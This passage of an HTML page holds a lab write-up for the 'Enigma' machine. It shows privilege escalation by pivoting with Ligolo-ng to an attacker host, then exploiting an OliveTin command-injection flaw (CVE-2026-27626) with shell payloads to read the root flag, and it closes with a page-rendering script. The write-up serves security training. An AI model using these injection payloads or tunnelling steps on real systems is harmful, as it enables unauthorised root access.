+We successfully gained access as `haris`.
+
+## Privilege Escalation
+
+First, we retrieved the user flag:
+
+```
+cat /home/haris/user.txt
+
+8754a<SNIP>6d63b
+```
+
+Now that we had access as a legitimate local user, we started enumerating the system again. During this process, we discovered a listening port that was not accessible externally. This indicated that a service was bound to localhost:
+
+```
+netstat -ano
+
+<SNIP>
+
+tcp        0      0 127.0.0.1:1337          0.0.0.0:*               LISTEN      off (0.00/0/0)
+
+<SNIP>
+```
+
+To access this service, we transferred Ligolo-ng to the target using `wget` and connected the agent to our local Ligolo-ng proxy:
+
+```
+# On our local machine
+sudo ligolo-proxy -selfcert
+
+# On the target
+./agent -connect 10.10.15.165:11601 -ignore-cert
+
+# On our local machine
+ligolo-ng » session
+? Specify a session : 1 - haris@enigma - 10.129.239.191:42708 - a2dead832ffa
+[Agent : haris@enigma] » autoroute
+? Select routes to add: 10.129.239.191/16
+? Create a new interface or use an existing one? Create a new interface
+? Enter interface name (leave empty for random name): ligolo
+INFO[0089] Using custom interface name: ligolo
+INFO[0089] Interface ligolo configured (will be created on tunnel start)
+INFO[0089] Creating routes for ligolo...
+? Start the tunnel? Yes
+INFO[0091] Starting tunnel to haris@enigma (a2dead832ffa)
+
+# On our local machine (run this in a separate terminal, not in the Ligolo-ng console)
+sudo ip route add 240.0.0.5/32 dev ligolo
+```
+
+With the pivot and route configured, we could access local services through the address `240.0.0.5`.
+
+Visiting the local service revealed that OliveTin version 3000.10.0 was running. This version is vulnerable to CVE-2026-27626.
+
+![](LABS/Labs/htb%20labs/Enigma/Pasted%20image%2020261202143740.png)
+
+The vulnerability works as follows:
+
+> OliveTin's shell mode safety check (`checkShellArgumentSafety`) blocks several dangerous argument types but does not block the `password` argument type. A user-supplied password argument can therefore contain shell metacharacters that result in arbitrary OS command execution. A second, independent attack vector allows unauthenticated RCE through webhook-extracted JSON values, which bypass the type-safety checks before reaching `sh -c`.
+
+This means that if an action accepts a password-type input, we may be able to inject shell commands through that input.
+
+The **Backup Database** action contained such an input field, making it a good candidate to test:
+
+![](LABS/Labs/htb%20labs/Enigma/Pasted%20image%2020261202144218.png)
+
+We constructed a command injection payload to test whether arbitrary commands could be executed:
+
+```
+'; id; echo'
+```
+
+The command executed successfully:
+
+![](LABS/Labs/htb%20labs/Enigma/Pasted%20image%2020261202150103.png)
+
+With command execution confirmed, we retrieved the root flag using the following payload:
+
+```
+'; cat /root/root.txt; echo '
+```
+
+The output revealed the root flag:
+
+![](LABS/Labs/htb%20labs/Enigma/Pasted%20image%2020261202150251.png)
+
+And that's root!
+
+---
+
+# Lessons Learned
+
+When I had access as `www-data`, I ran LinPEAS but overlooked the credentials it had identified. I was too focused on investigating the OliveTin application, which led me down a deeper rabbit hole than necessary.
+
+It seems that the `www-data` user could not access port 1337 for some reason. After switching to `haris`, I was able to enumerate the local service through the Ligolo-ng tunnel.
+
+The main lesson here is to avoid tunnel vision during enumeration. Always review the output of your enumeration tools carefully, even when you think you have already identified the most promising attack path.
+
+Keep cool, stay frosty.</script>
+<script>
+(() => {
+  const article = document.querySelector('main .article');
+  const assetMap = {
+    'Pasted image 20261202115128.png': 'enigma-assets/01-nfs-credentials.png',
+    'Pasted image 20261202115423.png': 'enigma-assets/02-roundcube-login.png',
+    'Pasted image 20261202115711.png': 'enigma-assets/03-roundcube-welcome.png',
+    'Pasted image 20261202120502.png': 'enigma-assets/04-sarah-email.png',
+    'Pasted image 20261202120817.png': 'enigma-assets/05-openstamanager.png',
+    'Pasted image 20261202143740.png': 'enigma-assets/06-olivetin.png',
+    'Pasted image 20261202144218.png': 'enigma-assets/07-backup-database.png',
+    'Pasted image 20261202150103.png': 'enigma-assets/08-command-execution.png',
+    'Pasted image 20261202150251.png': 'enigma-assets/09-root-flag.png'
+  };
+  const escape = value => value.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+  const inline = value => escape(value)
+    .replace(/`([^`]+)`/g, '<code>$1</code>')
+    .replace(/\*\*([^*]+)\*\*/g, '<strong>$1</strong>')
+    .replace(/\[([^\]]+)\]\((https?:[^)]+)\)/g, '<a href="$2" target="_blank" rel="noreferrer">$1</a>');
+  const render = source => {
+    const lines = source.replace(/\r/g, '').split('\n');
+    let html = '', code = [], paragraph = [], quote = [], list = [], fenced = false;
+    const flushParagraph = () => { if (paragraph.length) { html += `<p>${inline(paragraph.join(' '))}</p>`; paragraph = []; } };
+    const flushQuote = () => { if (quote.length) { html += `<blockquote>${inline(quote.join(' '))}</blockquote>`; quote = []; } };
+    const flushList = () => { if (list.length) { html += `<ol>${list.map(item => `<li>${inline(item)}</li>`).join('')}</ol>`; list = []; } };
+    const flushCode = () => { if (code.length) { html += `<pre><code>${escape(code.join('\n'))}</code></pre>`; code = []; } };
+    const flush = () => { flushParagraph(); flushQuote(); flushList(); };
+    for (const line of lines) {
+      if (line.startsWith('```')) { if (fenced) { flushCode(); } else { flush(); } fenced = !fenced; continue; }
+      if (fenced) { code.push(line); continue; }
+      const image = line.match(/^!\[\]\((.+)\)$/);
+      if (image) { flush(); const name = decodeURIComponent(image[1].split('/').pop()); const src = assetMap[name] || image[1]; html += `<figure class="figure"><img src="${src}" alt="Enigma write-up screenshot" /></figure>`; continue; }
+      const heading = line.match(/^(#{1,2})\s+(.+)$/);
+      if (heading) { flush(); html += `<h2>${inline(heading[2])}</h2>`; continue; }
+      if (line === '---') { flush(); html += '<hr>'; continue; }
+      if (line.startsWith('> ')) { flushParagraph(); flushList(); quote.push(line.slice(2)); continue; }
+      const item = line.match(/^\d+\.\s+(.+)$/);
+      if (item) { flushParagraph(); flushQuote(); list.push(item[1]); continue; }
+      if (!line.trim()) { if (list.length) continue; flush(); continue; }
+      flushQuote(); flushList(); paragraph.push(line.trim());
+    }
+    if (fenced) flushCode(); else flush();
+    return html;
+  };
+  article.innerHTML = render(document.querySelector('#writeup-source').textContent);
+  article.classList.remove('article--loading');
+})();
+</script>
+</body>
+</html>
